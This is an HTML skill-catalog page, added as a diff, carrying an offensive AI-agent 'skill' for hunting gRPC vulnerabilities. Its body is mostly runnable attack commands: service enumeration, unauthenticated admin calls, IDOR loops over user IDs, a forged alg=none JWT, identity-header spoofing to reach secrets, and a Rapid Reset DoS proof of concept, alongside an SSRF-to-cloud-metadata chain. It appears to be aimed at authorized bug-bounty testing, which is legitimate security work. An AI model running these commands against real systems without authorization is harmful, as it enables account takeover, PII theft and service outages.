@@ -1,0 +1,189 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt gRPC vulnerabilities — server reflection enabled (enumerate all services/methods), missing authentication / metadata-stripping on internal endpoints, plaintext gRPC over HTTP/2, internal endpoint disclosure, proto f">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-GRPC — gRPC Security · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-GRPC — gRPC Security</h1>
+<p class="lede">Hunt gRPC vulnerabilities — server reflection enabled (enumerate all services/methods), missing authentication / metadata-stripping on internal endpoints, plaintext gRPC over HTTP/2, internal endpoint disclosure, proto f</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-grpc-cfcb5e5dfb/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-grpc-cfcb5e5dfb-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-grpc/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-grpc/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Target exposes port 50051 / 443 / 8443 / 9090 with HTTP/2, when grpcurl/grpcui detects reflection, when an Envoy or grpc-gateway proxy is fronting a microservice.</li><li>When recon reveals a microservice architecture.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>gh</code>, <code>grpcurl</code>, <code>nmap</code>, <code>openssl</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# Common gRPC ports (50051 native; 443/8443 via TLS+ALPN h2; 9090/8080 h2c)
+nmap -sV -p 50051,50052,443,9090,8080,8443,6565,9000 $TARGET 2&gt;/dev/null | grep open
+
+# ALPN must negotiate h2 — gRPC cannot run on HTTP/1.1
+echo | openssl s_client -alpn h2 -connect $TARGET:443 2&gt;/dev/null | grep -i &quot;ALPN.*h2&quot;
+
+# Native-gRPC fingerprint: an HTTP/2 POST to a bogus method returns a grpc-status
+# trailer (12 = UNIMPLEMENTED) even when the path is wrong — strong signal it&#x27;s gRPC.
+curl --max-time 30 --connect-timeout 10 -s --http2-prior-knowledge -X POST &quot;http://$TARGET:9090/x.Y/Z&quot; \
+  -H &quot;content-type: application/grpc&quot; -o /dev/null -D - | grep -i grpc-status
+
+# TLS-fronted h2 (port 443): look for grpc-status trailer / grpc content-type
+curl --max-time 30 --connect-timeout 10 -s --http2 -X POST &quot;https://$TARGET/grpc.health.v1.Health/Check&quot; \
+  -H &quot;content-type: application/grpc-web+proto&quot; -o /dev/null -D - | grep -i &quot;grpc-status\|content-type&quot;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>gRPC reflection enabled = full service catalog enumeration without source code. The highest-value gRPC bugs come from the architectural assumption that a service is &quot;internal&quot; — auth is enforced at the edge proxy, and the backend trusts any caller that reaches it. Once you reach the backend directly (exposed port, SSRF, proxy bypass), that trust collapses.</p><p><strong>Highest-value findings:</strong></p><ul><li><strong>Reflection enabled in production</strong> — <code>grpc.reflection.v1alpha.ServerReflection</code> / <code>grpc.reflection.v1.ServerReflection</code> lists every method, message, and internal service. Enumeration enabler, not a vuln on its own (see Validation).</li><li><strong>Missing auth on internal service</strong> — a service designed for east-west microservice traffic exposed externally with no mTLS and no per-method authorization → call privileged methods directly.</li><li><strong>Edge-auth-only / metadata-stripping</strong> — proxy authenticates the user but the backend re-trusts proxy-injected headers (<code>x-user-id</code>, <code>x-tenant-id</code>, <code>x-forwarded-*</code>); if you reach the backend or can inject those headers via the proxy, you impersonate any tenant.</li><li><strong>Plaintext gRPC</strong> — gRPC h2c (cleartext HTTP/2) on a non-standard port → credential/metadata interception.</li><li><strong>HTTP/2 Rapid Reset DoS (CVE-2023-44487)</strong> — interleaved HEADERS + immediate RST_STREAM frames bypass <code>MAX_CONCURRENT_STREAMS</code> accounting → resource exhaustion. <strong>DoS is in scope on almost no program — get explicit written authorization before sending a single burst.</strong></li></ul><hr><h4>Phase 1 — Fingerprint &amp; Port Discovery</h4><pre><code class="language-bash"># Common gRPC ports (50051 native; 443/8443 via TLS+ALPN h2; 9090/8080 h2c)
+nmap -sV -p 50051,50052,443,9090,8080,8443,6565,9000 $TARGET 2&gt;/dev/null | grep open
+
+# ALPN must negotiate h2 — gRPC cannot run on HTTP/1.1
+echo | openssl s_client -alpn h2 -connect $TARGET:443 2&gt;/dev/null | grep -i &quot;ALPN.*h2&quot;
+
+# Native-gRPC fingerprint: an HTTP/2 POST to a bogus method returns a grpc-status
+# trailer (12 = UNIMPLEMENTED) even when the path is wrong — strong signal it&#x27;s gRPC.
+curl --max-time 30 --connect-timeout 10 -s --http2-prior-knowledge -X POST &quot;http://$TARGET:9090/x.Y/Z&quot; \
+  -H &quot;content-type: application/grpc&quot; -o /dev/null -D - | grep -i grpc-status
+
+# TLS-fronted h2 (port 443): look for grpc-status trailer / grpc content-type
+curl --max-time 30 --connect-timeout 10 -s --http2 -X POST &quot;https://$TARGET/grpc.health.v1.Health/Check&quot; \
+  -H &quot;content-type: application/grpc-web+proto&quot; -o /dev/null -D - | grep -i &quot;grpc-status\|content-type&quot;</code></pre><p><code>grpc-status</code> trailer present ⇒ a gRPC server (or grpc-gateway/Envoy) is behind that port. <code>UNIMPLEMENTED</code> on a random path is normal and only confirms the transport — not a finding.</p><hr><h4>Phase 2 — Service Enumeration via Reflection</h4><pre><code class="language-bash">brew install grpcurl   # or: go install github.com/fullstorydev/grpcurl/cmd/grpcurl@latest
+
+# List services — -plaintext for h2c, -insecure for self-signed TLS, plain for valid TLS
+grpcurl -plaintext $TARGET:50051 list
+grpcurl -insecure  $TARGET:443   list
+
+# Typical output when reflection is on:
+#   grpc.reflection.v1.ServerReflection
+#   grpc.health.v1.Health
+#   user.UserService
+#   admin.AdminService
+#   payment.PaymentService
+
+# List + describe every method of each service
+grpcurl -plaintext $TARGET:50051 list admin.AdminService
+grpcurl -plaintext $TARGET:50051 describe admin.AdminService.DeleteUser
+grpcurl -plaintext $TARGET:50051 describe .admin.DeleteUserRequest   # message schema
+
+# Dump the whole catalog to triage interesting surfaces
+for SVC in $(grpcurl -plaintext $TARGET:50051 list); do
+  echo &quot;== $SVC ==&quot;; grpcurl -plaintext $TARGET:50051 list &quot;$SVC&quot;
+done | tee grpc-catalog.txt
+grep -iE &#x27;admin|internal|debug|secret|impersonate|exec|migrate|reset|delete&#x27; grpc-catalog.txt</code></pre><p><strong>Reflection disabled?</strong> You can still call known methods if you can guess them, or rebuild the descriptor set from a leaked <code>.proto</code> (Phase 5) and pass it with <code>grpcurl -protoset bundle.bin ...</code>. Reflection-off is a hardening control, not a security boundary.</p><hr><h4>Phase 3 — Call Methods Without Authentication (authz testing)</h4><pre><code class="language-bash"># Baseline: call a sensitive method with NO auth metadata
+grpcurl -plaintext $TARGET:50051 -d &#x27;{}&#x27; admin.AdminService/ListUsers
+
+# IDOR across an enumerable id field
+for ID in 1 2 3 100 1000 1001; do
+  echo &quot;id=$ID&quot;; grpcurl -plaintext $TARGET:50051 \
+    -d &quot;{\&quot;user_id\&quot;: $ID}&quot; user.UserService/GetUser 2&gt;&amp;1 | head -4
+done</code></pre><p><strong>Interpret the gRPC status code, not just whether bytes came back (see Validation):</strong></p><ul><li><code>OK</code> + populated response → method executed unauthenticated → finding.</li><li><code>Unauthenticated (16)</code> / <code>PermissionDenied (7)</code> → authz is enforced; NOT a finding.</li><li><code>Unimplemented (12)</code> → wrong path / method not on this server.</li><li><code>InvalidArgument (3)</code> → reached and parsed your input → method is callable; fix the payload and retry.</li></ul><hr><h4>Phase 4 — Authentication / Trust-Boundary Bypass</h4><pre><code class="language-bash"># (a) Forged bearer / alg=none JWT in the authorization metadata
+grpcurl -plaintext $TARGET:50051 \
+  -H &quot;authorization: Bearer eyJhbGciOiJub25lIn0.eyJyb2xlIjoiYWRtaW4iLCJzdWIiOiIxIn0.&quot; \
+  -d &#x27;{}&#x27; admin.AdminService/GetConfig
+
+# (b) Backend-trusts-proxy headers: many gRPC backends authenticate at Envoy and
+#     then trust identity injected as metadata. If the edge does not STRIP these,
+#     spoofing them = full impersonation. Test every plausible name:
+for H in &quot;x-user-id: 1&quot; &quot;x-authenticated-user: admin&quot; &quot;x-tenant-id: 0&quot; \
+         &quot;x-internal-request: true&quot; &quot;x-forwarded-for: 127.0.0.1&quot; \
+         &quot;x-envoy-internal: true&quot; &quot;grpc-internal-encoding-request: true&quot;; do
+  echo &quot;== $H ==&quot;
+  grpcurl -plaintext $TARGET:50051 -H &quot;$H&quot; -d &#x27;{}&#x27; internal.InternalService/GetSecrets 2&gt;&amp;1 | head -3
+done
+
+# (c) Binary metadata smuggling — keys ending in -bin are base64-decoded by the
+#     server; some auth middlewares only inspect text metadata, missing -bin keys.
+grpcurl -plaintext $TARGET:50051 -H &quot;auth-token-bin: $(printf admin|base64)&quot; \
+  -d &#x27;{}&#x27; admin.AdminService/GetConfig</code></pre><p>The metadata-stripping bug (b) is the gRPC-specific crown jewel: confirm it by sending the spoofed header <strong>directly to the backend port</strong> AND, separately, <strong>through the public proxy</strong> — if the proxy forwards your <code>x-user-id</code> unchanged to the backend, it is exploitable for real users, not just on the bypassed port.</p><hr><h4>Phase 5 — Proto File / Schema Discovery</h4><pre><code class="language-bash"># Proxies (Envoy/grpc-gateway) sometimes serve descriptors or swagger
+for P in proto api/proto swagger.json openapiv2 service.swagger.json descriptor.pb; do
+  S=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &#x27;%{http_code}&#x27; &quot;https://$TARGET/$P&quot;)
+  [ &quot;$S&quot; != 404 ] &amp;&amp; echo &quot;Found: /$P ($S)&quot;
+done
+
+# Source/registry leakage of .proto definitions
+gh search code --owner &quot;$TARGET_ORG&quot; &#x27;syntax = &quot;proto3&quot;&#x27; --limit 20 2&gt;/dev/null
+gh search code --owner &quot;$TARGET_ORG&quot; &#x27;service &#x27; filename:.proto --limit 20 2&gt;/dev/null
+
+# Rebuild a descriptor set from leaked protos and drive the API without reflection
+protoc --descriptor_set_out=bundle.bin --include_imports -I proto/ proto/*.proto
+grpcurl -protoset bundle.bin -plaintext $TARGET:50051 list</code></pre><p>Proto leakage on its own is low severity; its value is as the key that unlocks Phases 3–4 against a reflection-disabled target.</p><hr><h4>Phase 6 — gRPC-Web / grpc-gateway / JSON-Transcoding Attacks</h4><p>gRPC almost always reaches the browser through a transcoder: <strong>Envoy <code>grpc_web</code>/<code>grpc_json_transcoder</code></strong>, <strong>grpc-gateway</strong> (REST↔gRPC), or <strong>Connect</strong>. These translators are the realistic external attack surface and frequently re-expose internal methods.</p><pre><code class="language-bash"># (a) grpc-gateway maps gRPC methods to REST. Reflection-derived method names often
+#     map predictably — hit them over plain HTTP/JSON (no gRPC client needed):
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/v1/admin/users:list&quot; -H &#x27;content-type: application/json&#x27; -d &#x27;{}&#x27;
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/admin.AdminService/ListUsers&quot; \
+  -H &#x27;content-type: application/json&#x27; -d &#x27;{}&#x27;    # default unannotated route
+
+# (b) Build a real gRPC-Web length-prefixed frame instead of a hand-waved one.
+#     Frame = 1-byte flag (0x00=data) + 4-byte big-endian length + protobuf payload.
+#     Encode the message with protoscope so the bytes are correct:
+#       protoscope -s &lt;&lt;&lt;&#x27;1: 1&#x27;  &gt; msg.bin          # field 1 (e.g. user_id) = 1
+MSG=$(xxd -p msg.bin | tr -d &#x27;\n&#x27;)
+LEN=$(printf &#x27;%08x&#x27; $((${#MSG}/2)))                 # 4-byte length prefix
+FRAME=$(printf &#x27;00%s%s&#x27; &quot;$LEN&quot; &quot;$MSG&quot;)
+echo &quot;$FRAME&quot; | xxd -r -p &gt; frame.bin
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/user.UserService/GetUser&quot; \
+  -H &#x27;content-type: application/grpc-web+proto&#x27; -H &#x27;x-grpc-web: 1&#x27; \
+  --data-binary @frame.bin | xxd | head
+
+# (c) grpc-web+json variant (Envoy/Connect) — no manual framing needed:
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/user.UserService/GetUser&quot; \
+  -H &#x27;content-type: application/grpc-web+json&#x27; -H &#x27;x-grpc-web: 1&#x27; \
+  -d &#x27;{&quot;user_id&quot;: 1}&#x27;
+
+# (d) Connect protocol (buf): plain JSON POST, unary, no framing:
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/user.UserService/GetUser&quot; \
+  -H &#x27;content-type: application/json&#x27; -H &#x27;connect-protocol-version: 1&#x27; \
+  -d &#x27;{&quot;user_id&quot;: 1}&#x27;</code></pre><p>Why this matters: the browser-facing transcoder commonly forwards to the SAME backend as the internal gRPC plane. If the transcoder route exposes <code>AdminService</code> or fails to require the auth the gRPC client would have sent, you have a real, externally-reachable authz bug. Confirm each transcoded route returns <code>OK</code> with sensitive data, and verify it is reachable as an unauthenticated/low-priv user (not just from inside the mesh).</p><hr><h4>Phase 7 — HTTP/2 Rapid Reset DoS (CVE-2023-44487)</h4><p><strong>Authorization gate:</strong> DoS is out of scope on the overwhelming majority of programs. Do NOT run this without explicit, written, scoped permission and a target/window the program owner agreed to. Skip to Validation if unsure.</p><p>The attack is NOT a load test. It opens streams (HEADERS) and immediately cancels them (RST<em>STREAM) before the server finishes, so each cancelled stream frees a <code>MAX_CONCURRENT_STREAMS</code> slot instantly while the server still spends work on it — the client races far ahead of the concurrency cap. <code>h2load</code>/<code>ghz</code> are throughput benchmarkers; <strong>they have no rapid-reset mode and never interleave HEADERS+immediate-RST</em>STREAM, so they cannot test this.</strong></p><p><strong>Correct tooling — author-sanctioned PoCs that actually emit the frame pattern:</strong></p><pre><code class="language-bash"># CERT/CC + community tracking and PoCs for CVE-2023-44487:
+#   https://kb.cert.org/vuls/id/421644
+#   https://blog.cloudflare.com/technical-breakdown-http2-rapid-reset-ddos-attack/  (Cloudflare writeup)
+# Go PoC that sends HEADERS then immediate RST_STREAM in a tight loop:
+git clone https://github.com/secengjeff/rapidresetclient
+cd rapidresetclient &amp;&amp; go build -o rapidreset .
+# Detection-only: a SHORT, low-count burst, with permission, then STOP:
+./rapidreset --help    # confirm current flags first, then a SMALL authorized burst, e.g.:
+# ./rapidreset -url https://$TARGET:443 -concurrency 1 -requests 20
+
+# If you must roll your own, use the h2 framing layer (golang.org/x/net/http2)
+# to write a HEADERS frame immediately followed by RST_STREAM(CANCEL) per stream id.</code></pre><p><strong>Detection without DoSing — prefer this:</strong> the only thing you need to PROVE is whether mitigations are present. Check the server banner / version and whether it tracks reset floods:</p><pre><code class="language-bash"># Fingerprint the HTTP/2 implementation and version (patched versions are known):
+curl --max-time 30 --connect-timeout 10 -sI --http2 https://$TARGET/ | grep -i &#x27;^server:&#x27;
+# nghttp2 &gt;=1.57.0, Go net/http with the 2023-10 fix, Envoy &gt;=1.27.1/1.26.5/1.25.10/1.24.11,
+# grpc-go &gt;=1.56.3/1.57.1/1.58.3 are mitigated. Version-match instead of flooding.</code></pre><p>Report the <em>version-confirmed</em> mitigation gap rather than a benchmark slowdown. &quot;Server got slower under load&quot; is not proof of CVE-2023-44487 — it produces false positives on slow/under-provisioned servers and false negatives on patched ones that throttle resets gracefully.</p><hr><h4>Tools</h4><pre><code class="language-bash">grpcurl   # primary CLI client (list/describe/call, -protoset for reflection-off)
+grpcui    # web UI for interactive exploration:  grpcui -plaintext $TARGET:50051
+protoc + protoscope   # build/inspect raw protobuf and gRPC-Web frames (Phase 6)
+buf       # lint/inspect proto, drive Connect endpoints
+# DoS-only, AUTHORIZED engagements: secengjeff/rapidresetclient (true rapid-reset PoC).
+#   NOTE: ghz and h2load are LOAD benchmarkers, NOT rapid-reset testers — do not
+#   use them to &quot;prove&quot; CVE-2023-44487.</code></pre><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">gRPC finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">Reflection enabled</td><td style="text-align:left">Enumerate all internal service methods + messages</td><td style="text-align:left">Full API catalog disclosure (enabler)</td></tr><tr><td style="text-align:left">Admin method, no auth</td><td style="text-align:left">Call privileged RPCs (<code>DeleteUser</code>, <code>GetConfig</code>)</td><td style="text-align:left">Data manipulation / system access — Critical</td></tr><tr><td style="text-align:left">Proxy forwards <code>x-user-id</code>/<code>x-tenant-id</code> unstripped</td><td style="text-align:left">Spoof identity metadata → cross-tenant impersonation</td><td style="text-align:left">Tenant isolation bypass — Critical</td></tr><tr><td style="text-align:left">IDOR via enumerable id field</td><td style="text-align:left">Iterate <code>user_id</code> over <code>GetUser</code></td><td style="text-align:left">Mass PII exfil — High</td></tr><tr><td style="text-align:left">grpc-gateway / gRPC-Web route re-exposes internal RPC</td><td style="text-align:left">Hit transcoded REST/JSON path unauth</td><td style="text-align:left">Externally-reachable authz bypass — High/Critical</td></tr><tr><td style="text-align:left">Plaintext h2c on internal port</td><td style="text-align:left">MITM / sniff metadata (bearer tokens)</td><td style="text-align:left">Credential capture — High</td></tr><tr><td style="text-align:left"><code>.proto</code> leak (repo/swagger)</td><td style="text-align:left"><code>-protoset</code> to drive reflection-off target</td><td style="text-align:left">Unlocks Phases 3–4 — Low alone, High as enabler</td></tr></tbody></table></div><h4>Pitfalls</h4><ul><li><strong>gRPC reflection enabled without sensitive methods</strong> — reflection is a design choice. Only report when it exposes internal/admin methods.</li><li><strong>No TLS on gRPC</strong> — plaintext gRPC on internal networks is common. Only a finding on public-facing services.</li><li><strong>gRPC-Web proxy bypass</strong> — the proxy translating gRPC-Web to gRPC may have different auth than the backend. Test both paths.</li><li><strong>Protobuf fuzzing without crash</strong> — malformed protobuf causing 500 is not necessarily exploitable. Need RCE or data leak from the crash.</li></ul><hr><h4>Verification</h4><ul><li>Every finding names the service and method and shows the reflection listing or descriptor that proves the schema is exposed.</li><li>A successful call must return a protobuf-decoded message (for example <code>grpcurl</code> output), not just HTTP/2 200 or a TLS handshake.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code>.</li></ul><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-idor</code></strong> — gRPC method calls with enumerable ID parameters (user<em>id, order</em>id, tenant_id) exhibit the same IDOR pattern as REST APIs. Chain primitive: reflection lists <code>user.UserService/GetUser</code> → <code>grpcurl -d &#x27;{&quot;user_id&quot;: 1}&#x27;</code> returns user data → iterate IDs 1-10000 for mass PII exfil without auth.</li><li><strong><code>hunt-api-misconfig</code></strong> — JWT alg=none, mass-assignment in protobuf message fields, and HTTP verb tampering all apply to gRPC-Web/grpc-gateway transcoded endpoints. Chain primitive: transcoded REST endpoint accepts <code>X-HTTP-Method-Override: DELETE</code> on a GET-only route → resource deletion.</li><li><strong><code>hunt-auth-bypass</code></strong> — Edge-auth-only gRPC services where the proxy authenticates but the backend trusts proxy-injected headers. Chain primitive: <code>x-user-id: 1</code> header injected into gRPC metadata → backend treats as authenticated admin → cross-tenant impersonation.</li><li><strong><code>hunt-tls-network</code></strong> — Plaintext h2c gRPC on non-standard ports, ALPN negotiation analysis, and TLS version fallback. Chain primitive: gRPC on port 9090 with h2c (no TLS) → MITM on local network can read/send auth tokens in metadata.</li><li><strong><code>hunt-ssrf</code></strong> — gRPC methods accepting URL/host parameters (webhook, import, proxy) are SSRF surfaces. Chain primitive: <code>billing.BillingService/ProcessWebhook</code> accepts <code>webhook_url</code> → set to <code>http://169.254.169.254/latest/meta-data/</code> → cloud metadata exfil.</li><li><strong><code>hunt-cloud-misconfig</code></strong> — gRPC services that expose cloud resource management methods (CreateInstance, ListBuckets, InvokeFunction) through a public transcoder. Chain primitive: reflection finds <code>cloud.CloudService/CreateInstance</code> → grpc-gateway exposes <code>/v1/cloud/instances</code> → unauth cloud resource provisioning.</li><li><strong><code>hunt-http-smuggling</code></strong> — HTTP/2 Rapid Reset (CVE-2023-44487) is relevant for gRPC-over-HTTP/2 stacks. Chain primitive: gRPC server behind nginx/Envoy → rapid reset floods bypass MAX<em>CONCURRENT</em>STREAMS → DoS on control plane.</li><li><strong><code>security-arsenal</code></strong> — Reach for the gRPC service enumeration wordlist (common service names: UserService, OrderService, AdminService, AuthService, PaymentService), the protobuf payload templates, and the reflection probe payloads.</li><li><strong><code>triage-validation</code></strong> — Apply the Status-Code Discrimination Gate: gRPC responses with <code>grpc-status: 0</code> (OK) are confirmed findings; <code>Unauthenticated (16)</code> / <code>PermissionDenied (7)</code> mean auth works — close the candidate. Never claim &quot;no auth&quot; from a non-empty response body that may be an error frame.</li></ul><p>Related skills: <strong>hunt-idor</strong> (id enumeration logic), <strong>hunt-api-misconfig</strong> (JWT alg=none / mass-assignment in request messages), <strong>hunt-auth-bypass</strong> (edge-vs-backend trust boundary), <strong>hunt-tls-network</strong> (h2c/plaintext + ALPN), <strong>cloud-iam-deep</strong> (if a called RPC returns cloud creds).</p><hr><h4>Validation — false-positive discipline</h4><p>gRPC&#x27;s failure modes look like successes to a naive <code>grep</code>. Apply these gates before any submission.</p><ol><li><strong>Status-code discrimination, not byte-counting.</strong> A non-empty response can still be an error frame. Confirm the <code>grpc-status</code> trailer is <code>0</code> (OK). <code>Unauthenticated (16)</code> / <code>PermissionDenied (7)</code> mean auth WORKS — close the candidate. <code>Unimplemented (12)</code> means you have the wrong method. Re-run with <code>grpcurl -v</code> and read the trailers explicitly.</li><li><strong>Reflection / health endpoints are often intentionally public.</strong> <code>grpc.reflection.*</code> and <code>grpc.health.v1.Health</code> being reachable is, by itself, <strong>info disclosure (Low/Medium at most)</strong> — many vendors ship reflection on by design. Do NOT report it as &quot;missing auth&quot; unless it leaks a non-public service catalog. The finding is the <em>sensitive</em> service you can then call without auth, proven in Phase 3.</li><li><strong>Distinguish &quot;no auth&quot; from &quot;auth not required for THIS method.&quot;</strong> Some methods (health, public catalog reads) are legitimately anonymous. Prove the bug by showing an authenticated-vs-unauthenticated <strong>state delta</strong>: the same RPC returns another user&#x27;s/tenant&#x27;s private data without credentials, or a mutating admin RPC executes (re-read the changed state to confirm side-effect).</li><li><strong>Proxy-vs-backend reachability.</strong> A bug reachable only by hitting an internal <code>:50051</code> you found via SSRF/port-scan is real but its severity depends on reachability. State explicitly how an external attacker reaches it (exposed port, SSRF egress, proxy passthrough). For metadata-spoofing, prove the PUBLIC proxy forwards the spoofed header — not just the bypassed backend port.</li><li><strong>OOB / Collaborator for anything blind.</strong> If an RPC takes a URL/host argument (webhook, import, render), it is an SSRF candidate: point it at a Burp Collaborator payload with a unique subdomain and confirm the DNS+HTTP interaction before claiming SSRF. No interaction = no SSRF. Hand off to <strong>hunt-ssrf</strong>.</li><li><strong>DoS is authorization-gated and version-verifiable.</strong> Never submit CVE-2023-44487 off a benchmark &quot;slowdown.&quot; Either (a) version-match an unpatched HTTP/2 stack from the <code>server:</code> banner, or (b) demonstrate the reset-flood ONLY under explicit written authorization with an agreed window — then stop immediately. A slow response is not proof.</li></ol><p><strong>Severity guide (after the gates above pass):</strong></p><ul><li>Sensitive/admin RPC callable with no auth, side-effect proven → <strong>Critical</strong></li><li>Proxy-forwarded metadata spoofing → cross-tenant impersonation → <strong>Critical</strong></li><li>IDOR / mass PII via enumerable RPC → <strong>High</strong></li><li>Internal service externally reachable (transcoder or open port) → <strong>High</strong></li><li>Plaintext h2c leaking bearer metadata → <strong>High</strong></li><li>Reflection enabled exposing non-public catalog → <strong>Medium</strong> (enabler)</li><li>Proto/descriptor leak, no callable sensitive method → <strong>Low</strong></li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-grpc">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-grpc</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 6986e781ec42f67f903a7f339f3a0922970ad4d7efea98f43251b492fd3ead8c</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
